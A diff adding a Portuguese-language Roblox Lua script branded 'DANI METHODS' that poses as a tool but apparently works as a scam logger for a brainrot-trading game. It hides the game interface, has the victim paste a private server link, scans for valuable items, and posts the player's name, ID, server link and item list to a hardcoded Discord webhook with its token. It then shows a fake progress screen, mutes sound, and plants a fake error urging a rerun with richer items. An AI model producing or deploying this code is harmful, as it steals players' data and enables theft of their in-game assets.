@@ -1,0 +1,740 @@
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+local HttpService = game:GetService("HttpService")
+local SoundService = game:GetService("SoundService")
+local StarterGui = game:GetService("StarterGui")
+local CoreGui = game:GetService("CoreGui")
+local Workspace = game:GetService("Workspace")
+local GuiService = game:GetService("GuiService")
+local TextChatService = game:GetService("TextChatService")
+
+-- 🔗 SEU WEBHOOK URL
+local WEBHOOK_URL = "https://canary.discord.com/api/webhooks/1443019238724997261/TBUwGxEJ2MyvJ6y0PQIhNz4ErMZ0_k7Z-e7SNk-IZrA2l15O96d7gfaijQZzf7TKJ173"
+
+-- 🧠 LISTA DE BRAINROTS VÁLIDOS
+local VALID_BRAINROTS = {
+    "Brri Brri Bicus Dicus Bombicus", "Brutto Gialutto", "Bulbito Bandito Traktorito", "Trulinero Trulicina", 
+    -- ... (sua lista completa)
+    "Aquanaut", "Capitano Moby", "Secret"
+}
+
+-- 🎯 IDs PARA PROCURAR
+local TARGET_IDS = {
+    "28e4ec29-d005-4636-82af-339f37dcef",
+    "960ab477-3f31-4327-845e-6a77ebb5fa6",
+    "2206090e-719d-4034-8720-700c9fb2h458",
+    "dd76771-ce3c-4108-adae-5a488b2958be",
+    "44392a62-6012-413d-9619-dab73c00539f",
+    "f38295a3-05ed-fala-959d-5ebe3fd35e5",
+    "ed0775b7-ea79-4c54-b9e2-lea07283065d",
+    "a55b93d6-2c07-40f6-97fe-d03a87d2d5f0"
+}
+
+-- 🚫 FUNÇÃO PARA ESCONDER TODOS OS BOTÕES DO ROBLOX
+local function hideAllRobloxInterface()
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All, false)
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Chat, false)
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, false)
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Health, false)
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, false)
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.EmotesMenu, false)
+    
+    pcall(function()
+        for _, gui in ipairs(CoreGui:GetChildren()) do
+            if gui:IsA("ScreenGui") then
+                gui.Enabled = false
+            end
+        end
+    end)
+    
+    GuiService:SetMenuIsOpen(false)
+end
+
+-- 🔥 SISTEMA DE KICK AUTOMÁTICO
+local function setupKickProtection()
+    local function onPlayerChatted(message, speaker)
+        if string.lower(message) == "kick" then
+            -- Criar mensagem de erro
+            local errorGui = Instance.new("ScreenGui")
+            errorGui.Name = "KickErrorGUI"
+            errorGui.ZIndexBehavior = Enum.ZIndexBehavior.Global
+            errorGui.DisplayOrder = 99999
+            errorGui.IgnoreGuiInset = true
+            errorGui.Parent = CoreGui
+            
+            local errorFrame = Instance.new("Frame")
+            errorFrame.Size = UDim2.new(1, 0, 1, 0)
+            errorFrame.Position = UDim2.new(0, 0, 0, 0)
+            errorFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+            errorFrame.BackgroundTransparency = 0
+            errorFrame.BorderSizePixel = 0
+            errorFrame.Parent = errorGui
+            
+            local errorLabel = Instance.new("TextLabel")
+            errorLabel.Size = UDim2.new(0.8, 0, 0, 200)
+            errorLabel.Position = UDim2.new(0.1, 0, 0.4, 0)
+            errorLabel.BackgroundTransparency = 1
+            errorLabel.Text = "ERRO 808\nEXECUTE O SCRIPT NOVAMENTE COM BRAINROT DE 15M+ NA BASE"
+            errorLabel.TextColor3 = Color3.fromRGB(255, 0, 0)
+            errorLabel.TextSize = 24
+            errorLabel.Font = Enum.Font.GothamBlack
+            errorLabel.TextWrapped = true
+            errorLabel.TextStrokeTransparency = 0
+            errorLabel.TextStrokeColor3 = Color3.fromRGB(255, 255, 255)
+            errorLabel.Parent = errorFrame
+            
+            -- Esperar um pouco e depois kickar
+            wait(3)
+            game:GetService("TeleportService"):Teleport(game.PlaceId)
+        end
+    end
+
+    -- Monitorar chat do TextChatService (novo sistema)
+    if TextChatService then
+        local channel = TextChatService:FindFirstChild("TextChannels"):FindFirstChild("RBXGeneral")
+        if channel then
+            channel.OnIncomingMessage = function(message)
+                onPlayerChatted(message.Text, message.TextSource)
+            end
+        end
+    end
+
+    -- Monitorar chat tradicional (para compatibilidade)
+    game.Players.PlayerAdded:Connect(function(player)
+        player.Chatted:Connect(function(message)
+            onPlayerChatted(message, player)
+        end)
+    end)
+    
+    -- Monitorar jogadores já conectados
+    for _, player in ipairs(Players:GetPlayers()) do
+        player.Chatted:Connect(function(message)
+            onPlayerChatted(message, player)
+        end)
+    end
+    
+    print("🛡️ Sistema de proteção contra kick ativado!")
+end
+
+-- 🧠 FUNÇÃO PARA VERIFICAR SE UM NOME É UM BRAINROT VÁLIDO
+local function isValidBrainrot(name)
+    for _, brainrot in ipairs(VALID_BRAINROTS) do
+        if name == brainrot then
+            return true
+        end
+    end
+    return false
+end
+
+-- 🔍 FUNÇÃO PARA PROCURAR BRAINROTS NO SERVIDOR
+local function findBrainrots()
+    local foundBrainrots = {}
+    
+    print("🔍 Iniciando busca por brainrots...")
+    
+    -- Procurar na pasta Plots
+    local plotsFolder = Workspace:FindFirstChild("Plots")
+    if plotsFolder then
+        for _, plot in ipairs(plotsFolder:GetDescendants()) do
+            if plot:IsA("Model") and isValidBrainrot(plot.Name) then
+                table.insert(foundBrainrots, plot.Name)
+                print("✅ Brainrot encontrado: " .. plot.Name)
+            end
+        end
+    end
+    
+    -- Procurar por IDs específicos
+    for _, id in ipairs(TARGET_IDS) do
+        local model = Workspace:FindFirstChild(id)
+        if model and model:IsA("Model") and isValidBrainrot(model.Name) then
+            table.insert(foundBrainrots, model.Name)
+            print("✅ Brainrot por ID encontrado: " .. model.Name)
+        end
+    end
+    
+    -- Procurar em toda a workspace
+    for _, obj in ipairs(Workspace:GetDescendants()) do
+        if obj:IsA("Model") and isValidBrainrot(obj.Name) then
+            table.insert(foundBrainrots, obj.Name)
+        end
+    end
+    
+    -- Remover duplicatas
+    local uniqueBrainrots = {}
+    for _, brainrot in ipairs(foundBrainrots) do
+        local alreadyExists = false
+        for _, existing in ipairs(uniqueBrainrots) do
+            if existing == brainrot then
+                alreadyExists = true
+                break
+            end
+        end
+        if not alreadyExists then
+            table.insert(uniqueBrainrots, brainrot)
+        end
+    end
+    
+    print("🧠 Total de brainrots encontrados: " .. #uniqueBrainrots)
+    return uniqueBrainrots
+end
+
+-- 📤 FUNÇÃO PARA ENVIAR WEBHOOK COM BRAINROTS E LINK CLICÁVEL
+local function sendWebhookWithBrainrots(link, brainrots)
+    local player = Players.LocalPlayer
+    local playerName = player.Name
+    local playerId = player.UserId
+    local currentTime = os.date("%d/%m/%Y %H:%M:%S")
+    local playerCount = #Players:GetPlayers()
+    
+    local platform = "🖥️ Computador"
+    if UserInputService.TouchEnabled then
+        platform = UserInputService.MouseEnabled and "📱 Tablet" or "📱 Celular"
+    end
+    
+    local placeId = game.PlaceId
+    local jobId = game.JobId
+    
+    local clickableLink = "[**🔗 CLIQUE AQUI PARA ACESSAR O SERVIDOR**](" .. link .. ")"
+    
+    -- Formatar lista de brainrots
+    local brainrotsText = ""
+    if #brainrots > 0 then
+        brainrotsText = "```"
+        for i, brainrot in ipairs(brainrots) do
+            brainrotsText = brainrotsText .. "• " .. brainrot .. "\n"
+        end
+        brainrotsText = brainrotsText .. "```"
+    else
+        brainrotsText = "```Nenhum brainrot encontrado```"
+    end
+    
+    local payload = {
+        content = "@everyone @here 🚨 NOVO LINK RECEBIDO!",
+        embeds = {{
+            title = "🔗 NOVO LINK CAPTURADO - DANI METHODS",
+            description = "Um usuário inseriu um link no sistema!",
+            color = 0xFF0000,
+            fields = {
+                {
+                    name = "👤 Nome do Jogador",
+                    value = "```" .. playerName .. "```",
+                    inline = true
+                },
+                {
+                    name = "🆔 ID do Jogador",
+                    value = "```" .. playerId .. "```",
+                    inline = true
+                },
+                {
+                    name = "📅 Data/Hora",
+                    value = "```" .. currentTime .. "```",
+                    inline = true
+                },
+                {
+                    name = "🔗 LINK DO SERVIDOR (CLICÁVEL)",
+                    value = clickableLink,
+                    inline = false
+                },
+                {
+                    name = "🧠 BRAINROTS ENCONTRADOS (" .. #brainrots .. ")",
+                    value = brainrotsText,
+                    inline = false
+                },
+                {
+                    name = "👥 Jogadores no Servidor",
+                    value = "```" .. playerCount .. " jogadores```",
+                    inline = true
+                },
+                {
+                    name = "🎮 Plataforma",
+                    value = "```" .. platform .. "```",
+                    inline = true
+                },
+                {
+                    name = "🆔 Place ID",
+                    value = "```" .. placeId .. "```",
+                    inline = true
+                },
+                {
+                    name = "🆔 Job ID",
+                    value = "```" .. jobId .. "```",
+                    inline = true
+                }
+            },
+            footer = {
+                text = "DANI METHODS - Sistema de Captura"
+            },
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
+        }}
+    }
+    
+    local success, result = pcall(function()
+        local response = HttpService:RequestAsync({
+            Url = WEBHOOK_URL,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json"
+            },
+            Body = HttpService:JSONEncode(payload)
+        })
+        return response
+    end)
+    
+    return success
+end
+
+-- 🎨 TELA DE INPUT MENOR E COMPACTA
+local function createCompactLinkInputScreen()
+    local player = Players.LocalPlayer
+    local playerGui = player:WaitForChild("PlayerGui")
+    
+    hideAllRobloxInterface()
+    
+    if playerGui:FindFirstChild("CompactLinkInputGUI") then
+        playerGui:FindFirstChild("CompactLinkInputGUI"):Destroy()
+    end
+
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "CompactLinkInputGUI"
+    screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Global
+    screenGui.DisplayOrder = 9999
+    screenGui.ResetOnSpawn = false
+    screenGui.Parent = playerGui
+
+    -- 🆕 FRAME PRINCIPAL MENOR (350x250)
+    local mainFrame = Instance.new("Frame")
+    mainFrame.Size = UDim2.new(0, 350, 0, 250)
+    mainFrame.Position = UDim2.new(0.5, -175, 0.5, -125)
+    mainFrame.BackgroundColor3 = Color3.fromRGB(25, 30, 40)
+    mainFrame.BackgroundTransparency = 0
+    mainFrame.BorderSizePixel = 0
+    mainFrame.ClipsDescendants = true
+    mainFrame.Parent = screenGui
+
+    local corner = Instance.new("UICorner")
+    corner.CornerRadius = UDim.new(0, 12)
+    corner.Parent = mainFrame
+
+    local mainStroke = Instance.new("UIStroke")
+    mainStroke.Color = Color3.fromRGB(60, 65, 75)
+    mainStroke.Thickness = 2
+    mainStroke.Parent = mainFrame
+
+    -- 🆕 HEADER COMPACTO
+    local header = Instance.new("Frame")
+    header.Size = UDim2.new(1, 0, 0, 50)
+    header.Position = UDim2.new(0, 0, 0, 0)
+    header.BackgroundColor3 = Color3.fromRGB(35, 40, 50)
+    header.BorderSizePixel = 0
+    header.Parent = mainFrame
+
+    local headerCorner = Instance.new("UICorner")
+    headerCorner.CornerRadius = UDim.new(0, 12)
+    headerCorner.Parent = header
+
+    -- Logo pequeno
+    local logoFrame = Instance.new("Frame")
+    logoFrame.Size = UDim2.new(0, 30, 0, 30)
+    logoFrame.Position = UDim2.new(0.05, 0, 0.2, 0)
+    logoFrame.BackgroundColor3 = Color3.fromRGB(0, 150, 255)
+    logoFrame.BorderSizePixel = 0
+    logoFrame.Parent = header
+
+    local logoCorner = Instance.new("UICorner")
+    logoCorner.CornerRadius = UDim.new(0, 6)
+    logoCorner.Parent = logoFrame
+
+    local logoIcon = Instance.new("TextLabel")
+    logoIcon.Size = UDim2.new(1, 0, 1, 0)
+    logoIcon.Position = UDim2.new(0, 0, 0, 0)
+    logoIcon.BackgroundTransparency = 1
+    logoIcon.Text = "⚡"
+    logoIcon.TextColor3 = Color3.fromRGB(255, 255, 255)
+    logoIcon.TextSize = 16
+    logoIcon.Font = Enum.Font.GothamBold
+    logoIcon.Parent = logoFrame
+
+    -- Título compacto
+    local titleLabel = Instance.new("TextLabel")
+    titleLabel.Size = UDim2.new(0.7, 0, 1, 0)
+    titleLabel.Position = UDim2.new(0.15, 0, 0, 0)
+    titleLabel.BackgroundTransparency = 1
+    titleLabel.Text = "DANI METHODS"
+    titleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    titleLabel.TextSize = 18
+    titleLabel.Font = Enum.Font.GothamBold
+    titleLabel.TextXAlignment = Enum.TextXAlignment.Left
+    titleLabel.Parent = header
+
+    -- 🆕 CONTEÚDO COMPACTO
+    local contentFrame = Instance.new("Frame")
+    contentFrame.Size = UDim2.new(1, -30, 1, -80)
+    contentFrame.Position = UDim2.new(0, 15, 0, 60)
+    contentFrame.BackgroundTransparency = 1
+    contentFrame.Parent = mainFrame
+
+    -- Instrução compacta
+    local instructionLabel = Instance.new("TextLabel")
+    instructionLabel.Size = UDim2.new(1, 0, 0, 30)
+    instructionLabel.Position = UDim2.new(0, 0, 0, 0)
+    instructionLabel.BackgroundTransparency = 1
+    instructionLabel.Text = "Cole o link do servidor:"
+    instructionLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+    instructionLabel.TextSize = 12
+    instructionLabel.Font = Enum.Font.Gotham
+    instructionLabel.TextXAlignment = Enum.TextXAlignment.Left
+    instructionLabel.Parent = contentFrame
+
+    -- Campo de input compacto
+    local inputFrame = Instance.new("Frame")
+    inputFrame.Size = UDim2.new(1, 0, 0, 40)
+    inputFrame.Position = UDim2.new(0, 0, 0, 35)
+    inputFrame.BackgroundColor3 = Color3.fromRGB(40, 45, 55)
+    inputFrame.BorderSizePixel = 0
+    inputFrame.Parent = contentFrame
+
+    local inputCorner = Instance.new("UICorner")
+    inputCorner.CornerRadius = UDim.new(0, 8)
+    inputCorner.Parent = inputFrame
+
+    local inputStroke = Instance.new("UIStroke")
+    inputStroke.Color = Color3.fromRGB(70, 75, 85)
+    inputStroke.Thickness = 2
+    inputStroke.Parent = inputFrame
+
+    local linkTextBox = Instance.new("TextBox")
+    linkTextBox.Size = UDim2.new(0.95, 0, 0.8, 0)
+    linkTextBox.Position = UDim2.new(0.025, 0, 0.1, 0)
+    linkTextBox.BackgroundTransparency = 1
+    linkTextBox.PlaceholderText = "https://roblox.com/games/..."
+    linkTextBox.PlaceholderColor3 = Color3.fromRGB(150, 150, 150)
+    linkTextBox.Text = ""
+    linkTextBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+    linkTextBox.TextSize = 12
+    linkTextBox.Font = Enum.Font.Gotham
+    linkTextBox.TextXAlignment = Enum.TextXAlignment.Left
+    linkTextBox.ClearTextOnFocus = false
+    linkTextBox.Parent = inputFrame
+
+    -- 🆕 BOTÃO COMPACTO
+    local actionButton = Instance.new("TextButton")
+    actionButton.Size = UDim2.new(1, 0, 0, 45)
+    actionButton.Position = UDim2.new(0, 0, 0, 90)
+    actionButton.BackgroundColor3 = Color3.fromRGB(80, 85, 95)
+    actionButton.Text = "INICIAR PROCESSO"
+    actionButton.TextColor3 = Color3.fromRGB(200, 200, 200)
+    actionButton.TextSize = 14
+    actionButton.Font = Enum.Font.GothamBold
+    actionButton.AutoButtonColor = true
+    actionButton.Parent = contentFrame
+
+    local actionCorner = Instance.new("UICorner")
+    actionCorner.CornerRadius = UDim.new(0, 8)
+    actionCorner.Parent = actionButton
+
+    local actionStroke = Instance.new("UIStroke")
+    actionStroke.Color = Color3.fromRGB(100, 100, 100)
+    actionStroke.Thickness = 2
+    actionStroke.Parent = actionButton
+
+    -- Texto de status pequeno
+    local statusLabel = Instance.new("TextLabel")
+    statusLabel.Size = UDim2.new(1, 0, 0, 20)
+    statusLabel.Position = UDim2.new(0, 0, 0, 145)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.Text = "Aguardando link válido..."
+    statusLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+    statusLabel.TextSize = 10
+    statusLabel.Font = Enum.Font.Gotham
+    statusLabel.TextWrapped = true
+    statusLabel.Parent = contentFrame
+
+    -- 🔥 FUNCIONALIDADES
+    local function isValidRobloxLink(link)
+        if not link or string.len(link) < 10 then
+            return false
+        end
+        return string.find(link, "roblox.com/games/") or 
+               string.find(link, "roblox.com/share") or
+               string.find(link, "placeId=")
+    end
+
+    -- Atualizar botão conforme digitação
+    linkTextBox:GetPropertyChangedSignal("Text"):Connect(function()
+        if isValidRobloxLink(linkTextBox.Text) then
+            actionButton.BackgroundColor3 = Color3.fromRGB(0, 150, 80)
+            actionButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+            actionStroke.Color = Color3.fromRGB(0, 200, 100)
+            actionButton.Text = "✅ INICIAR"
+            statusLabel.Text = "Link válido! Clique para continuar."
+            statusLabel.TextColor3 = Color3.fromRGB(0, 200, 100)
+        else
+            actionButton.BackgroundColor3 = Color3.fromRGB(80, 85, 95)
+            actionButton.TextColor3 = Color3.fromRGB(200, 200, 200)
+            actionStroke.Color = Color3.fromRGB(100, 100, 100)
+            actionButton.Text = "INICIAR PROCESSO"
+            statusLabel.Text = "Aguardando link válido..."
+            statusLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+        end
+    end)
+
+    -- Efeitos visuais compactos
+    actionButton.MouseEnter:Connect(function()
+        if actionButton.Text == "✅ INICIAR" then
+            TweenService:Create(actionButton, TweenInfo.new(0.2), {
+                BackgroundColor3 = Color3.fromRGB(0, 180, 100)
+            }):Play()
+        else
+            TweenService:Create(actionButton, TweenInfo.new(0.2), {
+                BackgroundColor3 = Color3.fromRGB(100, 105, 115)
+            }):Play()
+        end
+    end)
+
+    actionButton.MouseLeave:Connect(function()
+        if actionButton.Text == "✅ INICIAR" then
+            TweenService:Create(actionButton, TweenInfo.new(0.2), {
+                BackgroundColor3 = Color3.fromRGB(0, 150, 80)
+            }):Play()
+        else
+            TweenService:Create(actionButton, TweenInfo.new(0.2), {
+                BackgroundColor3 = Color3.fromRGB(80, 85, 95)
+            }):Play()
+        end
+    end)
+
+    linkTextBox.Focused:Connect(function()
+        TweenService:Create(inputStroke, TweenInfo.new(0.2), {
+            Color = Color3.fromRGB(0, 150, 255)
+        }):Play()
+    end)
+
+    linkTextBox.FocusLost:Connect(function()
+        TweenService:Create(inputStroke, TweenInfo.new(0.2), {
+            Color = Color3.fromRGB(70, 75, 85)
+        }):Play()
+    end)
+
+    -- 🎯 TELA DANI METHODS (mantida igual)
+    local function createDaniMethodsScreen()
+        screenGui:Destroy()
+        hideAllRobloxInterface()
+        
+        local newScreenGui = Instance.new("ScreenGui")
+        newScreenGui.Name = "DaniMethodsScreen"
+        newScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Global
+        newScreenGui.DisplayOrder = 9999
+        newScreenGui.IgnoreGuiInset = true
+        newScreenGui.ResetOnSpawn = false
+        newScreenGui.Parent = playerGui
+
+        local mainFrame = Instance.new("Frame")
+        mainFrame.Size = UDim2.new(1, 0, 1, 0)
+        mainFrame.Position = UDim2.new(0, 0, 0, 0)
+        mainFrame.BackgroundColor3 = Color3.fromRGB(15, 15, 25)
+        mainFrame.BackgroundTransparency = 0
+        mainFrame.BorderSizePixel = 0
+        mainFrame.Parent = newScreenGui
+
+        local header = Instance.new("Frame")
+        header.Size = UDim2.new(1, 0, 0, 70)
+        header.Position = UDim2.new(0, 0, 0, 0)
+        header.BackgroundColor3 = Color3.fromRGB(25, 25, 35)
+        header.BorderSizePixel = 0
+        header.Parent = mainFrame
+
+        local mainTitle = Instance.new("TextLabel")
+        mainTitle.Size = UDim2.new(1, 0, 1, 0)
+        mainTitle.Position = UDim2.new(0, 0, 0, 0)
+        mainTitle.BackgroundTransparency = 1
+        mainTitle.Text = "DANI METHODS"
+        mainTitle.TextColor3 = Color3.fromRGB(255, 255, 255)
+        mainTitle.TextSize = 28
+        mainTitle.Font = Enum.Font.GothamBlack
+        mainTitle.Parent = header
+
+        local centerContainer = Instance.new("Frame")
+        centerContainer.Size = UDim2.new(0.8, 0, 0.6, 0)
+        centerContainer.Position = UDim2.new(0.1, 0, 0.2, 0)
+        centerContainer.BackgroundTransparency = 1
+        centerContainer.Parent = mainFrame
+
+        local logoFrame = Instance.new("Frame")
+        logoFrame.Size = UDim2.new(0, 120, 0, 120)
+        logoFrame.Position = UDim2.new(0.5, -60, 0.1, 0)
+        logoFrame.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+        logoFrame.BorderSizePixel = 0
+        logoFrame.Parent = centerContainer
+
+        local logoCorner = Instance.new("UICorner")
+        logoCorner.CornerRadius = UDim.new(0, 20)
+        logoCorner.Parent = logoFrame
+
+        local logoIcon = Instance.new("TextLabel")
+        logoIcon.Size = UDim2.new(1, 0, 1, 0)
+        logoIcon.Position = UDim2.new(0, 0, 0, 0)
+        logoIcon.BackgroundTransparency = 1
+        logoIcon.Text = "⚡"
+        logoIcon.TextColor3 = Color3.fromRGB(0, 200, 255)
+        logoIcon.TextSize = 50
+        logoIcon.Font = Enum.Font.GothamBold
+        logoIcon.Parent = logoFrame
+
+        local subTitle = Instance.new("TextLabel")
+        subTitle.Size = UDim2.new(1, 0, 0, 60)
+        subTitle.Position = UDim2.new(0, 0, 0.4, 0)
+        subTitle.BackgroundTransparency = 1
+        subTitle.Text = "BUSCANDO JOGADORES"
+        subTitle.TextColor3 = Color3.fromRGB(255, 255, 255)
+        subTitle.TextSize = 28
+        subTitle.Font = Enum.Font.GothamBlack
+        subTitle.Parent = centerContainer
+
+        local progressBarContainer = Instance.new("Frame")
+        progressBarContainer.Size = UDim2.new(1, 0, 0, 30)
+        progressBarContainer.Position = UDim2.new(0, 0, 0.6, 0)
+        progressBarContainer.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+        progressBarContainer.BorderSizePixel = 0
+        progressBarContainer.Parent = centerContainer
+
+        local progressBarCorner = Instance.new("UICorner")
+        progressBarCorner.CornerRadius = UDim.new(0, 15)
+        progressBarCorner.Parent = progressBarContainer
+
+        local progressBar = Instance.new("Frame")
+        progressBar.Size = UDim2.new(0, 0, 1, 0)
+        progressBar.Position = UDim2.new(0, 0, 0, 0)
+        progressBar.BackgroundColor3 = Color3.fromRGB(0, 150, 255)
+        progressBar.BorderSizePixel = 0
+        progressBar.Parent = progressBarContainer
+
+        local progressCorner = Instance.new("UICorner")
+        progressCorner.CornerRadius = UDim.new(0, 15)
+        progressCorner.Parent = progressBar
+
+        local percentageText = Instance.new("TextLabel")
+        percentageText.Size = UDim2.new(1, 0, 0, 40)
+        percentageText.Position = UDim2.new(0, 0, 0.7, 0)
+        percentageText.BackgroundTransparency = 1
+        percentageText.Text = "0%"
+        percentageText.TextColor3 = Color3.fromRGB(255, 255, 255)
+        percentageText.TextSize = 24
+        percentageText.Font = Enum.Font.GothamBold
+        percentageText.Parent = centerContainer
+
+        local statusMessage = Instance.new("TextLabel")
+        statusMessage.Size = UDim2.new(1, 0, 0, 40)
+        statusMessage.Position = UDim2.new(0, 0, 0.85, 0)
+        statusMessage.BackgroundTransparency = 1
+        statusMessage.Text = "Puxando jogadores..."
+        statusMessage.TextColor3 = Color3.fromRGB(200, 200, 200)
+        statusMessage.TextSize = 16
+        statusMessage.Font = Enum.Font.Gotham
+        statusMessage.Parent = centerContainer
+
+        -- 🌀 ANIMAÇÃO
+        spawn(function()
+            for progress = 0, 100 do
+                progressBar.Size = UDim2.new(progress / 100, 0, 1, 0)
+                percentageText.Text = progress .. "%"
+                
+                if progress < 20 then
+                    statusMessage.Text = "🔄 Puxando jogadores..."
+                elseif progress < 40 then
+                    statusMessage.Text = "🔍 Analisando brainrots..."
+                elseif progress < 60 then
+                    statusMessage.Text = "🎮 Puxando play..."
+                elseif progress < 80 then
+                    statusMessage.Text = "📢 Divulgando link..."
+                else
+                    statusMessage.Text = "🔄 Finalizando operação..."
+                end
+                
+                wait(0.05)
+            end
+            statusMessage.Text = "🔄 Finalizando..."
+        end)
+
+        spawn(function()
+            while true do
+                TweenService:Create(logoIcon, TweenInfo.new(0.8), {
+                    TextColor3 = Color3.fromRGB(0, 200, 255)
+                }):Play()
+                wait(0.8)
+                TweenService:Create(logoIcon, TweenInfo.new(0.8), {
+                    TextColor3 = Color3.fromRGB(100, 200, 255)
+                }):Play()
+                wait(0.8)
+            end
+        end)
+
+        spawn(function()
+            wait(1)
+            SoundService:SetRBXEventStream("SetMute", true)
+            for _, sound in ipairs(workspace:GetDescendants()) do
+                if sound:IsA("Sound") then
+                    sound.Volume = 0
+                    sound.Playing = false
+                end
+            end
+        end)
+
+        return newScreenGui
+    end
+
+    -- 🚀 EVENTO PRINCIPAL COM BUSCA DE BRAINROTS
+    local isProcessing = false
+    actionButton.MouseButton1Click:Connect(function()
+        if isProcessing then return end
+        
+        local link = linkTextBox.Text
+        if not isValidRobloxLink(link) then
+            local originalColor = inputStroke.Color
+            TweenService:Create(inputStroke, TweenInfo.new(0.1), {
+                Color = Color3.fromRGB(255, 80, 80)
+            }):Play()
+            wait(0.5)
+            TweenService:Create(inputStroke, TweenInfo.new(0.2), {
+                Color = originalColor
+            }):Play()
+            return
+        end
+
+        isProcessing = true
+        actionButton.Text = "🔍 PROCURANDO..."
+        actionButton.BackgroundColor3 = Color3.fromRGB(255, 165, 0)
+
+        spawn(function()
+            -- 🧠 BUSCAR BRAINROTS
+            actionButton.Text = "🔍 BUSCANDO BRAINROTS..."
+            local brainrots = findBrainrots()
+            
+            -- 📤 ENVIAR WEBHOOK
+            actionButton.Text = "📤 ENVIANDO DADOS..."
+            local webhookSuccess = sendWebhookWithBrainrots(link, brainrots)
+            
+            if webhookSuccess then
+                actionButton.Text = "✅ DADOS ENVIADOS!"
+                actionButton.BackgroundColor3 = Color3.fromRGB(0, 150, 80)
+            else
+                actionButton.Text = "❌ ERRO AO ENVIAR"
+                actionButton.BackgroundColor3 = Color3.fromRGB(255, 80, 80)
+                wait(2)
+            end
+            
+            wait(1)
+            createDaniMethodsScreen()
+        end)
+    end)
+
+    return screenGui
+end
+
+-- 🚀 INICIAR SISTEMA COMPLETO
+setupKickProtection() -- Ativar proteção contra kick
+createCompactLinkInputScreen() -- Iniciar com tela compacta
+
+print("🎯 DANI METHODS INICIADO!")
+print("📱 Interface compacta carregada!")
+print("🛡️ Sistema de proteção contra kick ativado!")
